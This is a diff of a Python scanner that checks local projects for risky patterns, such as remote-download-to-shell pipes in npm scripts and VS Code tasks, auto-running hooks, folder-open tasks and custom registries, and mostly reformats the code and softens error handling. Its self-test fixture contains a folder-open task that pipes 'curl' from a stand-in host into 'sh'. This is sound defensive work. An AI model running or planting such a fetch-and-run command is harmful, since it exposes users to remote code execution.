@@ -1,18 +1,31 @@
 """Read a local project for warning signs before trusting or running it."""
+
 import argparse
 import json
 import os
-from pathlib import Path
 import re
 import stat
 import tempfile
-
+from pathlib import Path
 
 MAX_BYTES = 2 * 1024 * 1024
 SKIP_DIRS = {".git", "node_modules", ".venv", "__pycache__"}
 SOURCE_EXTS = {
-    ".js", ".jsx", ".mjs", ".cjs", ".ts", ".tsx", ".mts", ".cts",
-    ".py", ".sh", ".bash", ".zsh", ".ps1", ".cmd", ".bat",
+    ".js",
+    ".jsx",
+    ".mjs",
+    ".cjs",
+    ".ts",
+    ".tsx",
+    ".mts",
+    ".cts",
+    ".py",
+    ".sh",
+    ".bash",
+    ".zsh",
+    ".ps1",
+    ".cmd",
+    ".bat",
 }
 JSONC_TOKENS = re.compile(r'"(?:\\.|[^"\\])*"|//[^\r\n]*|/\*[\s\S]*?\*/|,\s*(?=[}\]])')
 REMOTE_PIPE = re.compile(
@@ -91,13 +104,26 @@ def inspect_file(path, source):
             raise ValueError("expected a scripts object")
         for name, script in scripts.items():
             if not isinstance(script, str):
-                raise ValueError("expected script commands as text")
+                yield (
+                    "REVIEW",
+                    f"Script {name!r} could not be checked because it is not text.",
+                )
+                continue
             if REMOTE_PIPE.search(script) or POWERSHELL_REMOTE.search(script):
-                yield "HIGH", f"Script {name!r} passes downloaded content directly to a shell."
+                yield (
+                    "HIGH",
+                    f"Script {name!r} passes downloaded content directly to a shell.",
+                )
             elif NPM_HOOK.fullmatch(name):
-                yield "REVIEW", f"npm hook {name!r} can run automatically. Inspect its command."
+                yield (
+                    "REVIEW",
+                    f"npm hook {name!r} can run automatically. Inspect its command.",
+                )
             elif NPM_ENTRY.fullmatch(name):
-                yield "REVIEW", f"npm script {name!r} can run during startup or a build. Inspect its command."
+                yield (
+                    "REVIEW",
+                    f"npm script {name!r} can run during startup or a build. Inspect its command.",
+                )
         return
 
     if path.name == "tasks.json" or path.suffix == ".code-workspace":
@@ -107,34 +133,61 @@ def inspect_file(path, source):
         if not isinstance(data, dict) or not isinstance(data.get("tasks", []), list):
             raise ValueError("expected a task configuration")
         for index, task in enumerate(data.get("tasks", []), 1):
-            if not isinstance(task, dict) or not isinstance(task.get("runOptions", {}), dict):
-                raise ValueError("expected a task object")
-            if task.get("runOptions", {}).get("runOn") == "folderOpen":
-                yield "REVIEW", f"Task #{index} can run on folder open when automatic tasks are allowed."
+            if not isinstance(task, dict):
+                yield "REVIEW", f"Task #{index} is malformed and could not be checked."
+                continue
+            run_options = task.get("runOptions", {})
+            if not isinstance(run_options, dict):
+                yield "REVIEW", f"Task #{index} has malformed run options."
+            elif run_options.get("runOn") == "folderOpen":
+                yield (
+                    "REVIEW",
+                    f"Task #{index} can run on folder open when automatic tasks are allowed.",
+                )
             # Joining string values also catches commands split across command and args.
-            for config in (task, task.get("windows"), task.get("linux"), task.get("osx")):
+            for config in (
+                task,
+                task.get("windows"),
+                task.get("linux"),
+                task.get("osx"),
+            ):
                 if not isinstance(config, dict):
                     continue
                 args = config.get("args", [])
                 if not isinstance(args, list):
-                    raise ValueError("expected task arguments as an array")
-                command = " ".join(str(part) for part in [config.get("command", ""), *args])
+                    yield "REVIEW", f"Task #{index} has malformed arguments."
+                    args = []
+                command = " ".join(
+                    str(part) for part in [config.get("command", ""), *args]
+                )
                 if REMOTE_PIPE.search(command) or POWERSHELL_REMOTE.search(command):
-                    yield "HIGH", f"Task #{index} passes downloaded content directly to a shell."
+                    yield (
+                        "HIGH",
+                        f"Task #{index} passes downloaded content directly to a shell.",
+                    )
                     break
         return
 
     if path.name == ".npmrc":
         if re.search(r"^\s*(?:@[^\s:]+:)?registry\s*=", source, re.M | re.I):
-            yield "REVIEW", "Project sets a package registry. Confirm you recognize and trust it."
+            yield (
+                "REVIEW",
+                "Project sets a package registry. Confirm you recognize and trust it.",
+            )
         return
 
     match = REMOTE_PIPE.search(source) or POWERSHELL_REMOTE.search(source)
     if match:
         line = source.count("\n", 0, match.start()) + 1
-        yield "HIGH", f"Line {line} appears to pass downloaded content directly to a shell."
+        yield (
+            "HIGH",
+            f"Line {line} appears to pass downloaded content directly to a shell.",
+        )
     if SECRETS.search(source) and NETWORK.search(source) and EXECUTION.search(source):
-        yield "REVIEW", "One file mentions environment secrets, networking, and code execution. Check whether they are connected."
+        yield (
+            "REVIEW",
+            "One file mentions environment secrets, networking, and code execution. Check whether they are connected.",
+        )
 
 
 def is_link(path):
@@ -143,7 +196,9 @@ def is_link(path):
 
 
 def is_reparse_point(info):
-    return bool(getattr(info, "st_file_attributes", 0) & stat.FILE_ATTRIBUTE_REPARSE_POINT)
+    return bool(
+        getattr(info, "st_file_attributes", 0) & stat.FILE_ATTRIBUTE_REPARSE_POINT
+    )
 
 
 def scan(root):
@@ -170,7 +225,9 @@ def scan(root):
                 pass
             dirs.remove(name)
             skipped += 1
-            print(f"SKIPPED  {ascii(str(path.relative_to(root)))}  Linked or unreadable directory.")
+            print(
+                f"SKIPPED  {ascii(str(path.relative_to(root)))}  Linked or unreadable directory."
+            )
         dirs.sort()
 
         for name in sorted(files):
@@ -186,22 +243,32 @@ def scan(root):
                 findings = list(inspect_file(path, read_text(path)))
             except (OSError, ValueError, RecursionError) as error:
                 skipped += 1
-                print(f"SKIPPED  {label}  {type(error).__name__}. File could not be inspected.")
+                print(
+                    f"SKIPPED  {label}  {type(error).__name__}. File could not be inspected."
+                )
                 continue
             scanned += 1
             for level, message in findings:
                 counts[level] += 1
                 print(f"{level:7}  {label}  {ascii(message)[1:-1]}")
 
-    print(f"\n{scanned} files scanned | {skipped} skipped | {excluded} dependency or metadata directories excluded")
+    print(
+        f"\n{scanned} files scanned | {skipped} skipped | {excluded} dependency or metadata directories excluded"
+    )
     print(f"{counts['HIGH']} high | {counts['REVIEW']} review")
     if counts["HIGH"]:
-        print("STOP. Review the high findings before installing or running this project.")
+        print(
+            "STOP. Review the high findings before installing or running this project."
+        )
         return 2
     if skipped or counts["REVIEW"] or not scanned:
-        print("REVIEW FIRST. Check the findings, skipped files, or missing coverage before deciding.")
+        print(
+            "REVIEW FIRST. Check the findings, skipped files, or missing coverage before deciding."
+        )
         return 1
-    print("NO MATCHES. The scanned files matched none of these rules. Safety is unverified.")
+    print(
+        "NO MATCHES. The scanned files matched none of these rules. Safety is unverified."
+    )
     return 0
 
 
@@ -209,7 +276,10 @@ def self_test():
     from contextlib import redirect_stdout
     from io import StringIO
 
-    with tempfile.TemporaryDirectory() as directory, redirect_stdout(StringIO()) as output:
+    with (
+        tempfile.TemporaryDirectory() as directory,
+        redirect_stdout(StringIO()) as output,
+    ):
         root = Path(directory)
         manifest = root / "package.json"
         manifest.write_text('{"name":"demo"}', encoding="utf-8")
@@ -219,13 +289,14 @@ def self_test():
         editor = root / ".vscode"
         editor.mkdir()
         (editor / "tasks.json").write_text(
-            '{"tasks":[{"runOptions":{"runOn":"folderOpen", // comment\n},'
+            '{"tasks":[null,{"runOptions":{"runOn":"folderOpen", // comment\n},'
             '"command":"curl","args":["https://example.invalid", "|", "sh"]}]}',
             encoding="utf-8",
         )
-        assert scan(root) == 2
+        assert scan(root) == 2 and "Task #1 is malformed" in output.getvalue()
         (root / "app.js").write_text(
-            "// Text-only fixture: process.env, fetch(), child_process", encoding="utf-8"
+            "// Text-only fixture: process.env, fetch(), child_process",
+            encoding="utf-8",
         )
         assert scan(root) == 2 and "environment secrets" in output.getvalue()
         manifest.write_text("{ invalid", encoding="utf-8")
@@ -235,8 +306,14 @@ def self_test():
 
 def main():
     parser = argparse.ArgumentParser(description=__doc__)
-    parser.add_argument("folder", type=Path, nargs="?", help="local project folder to read")
-    parser.add_argument("--self-test", action="store_true", help="check the rules with inert fixture text")
+    parser.add_argument(
+        "folder", type=Path, nargs="?", help="local project folder to read"
+    )
+    parser.add_argument(
+        "--self-test",
+        action="store_true",
+        help="check the rules with inert fixture text",
+    )
     args = parser.parse_args()
     if args.self_test:
         self_test()
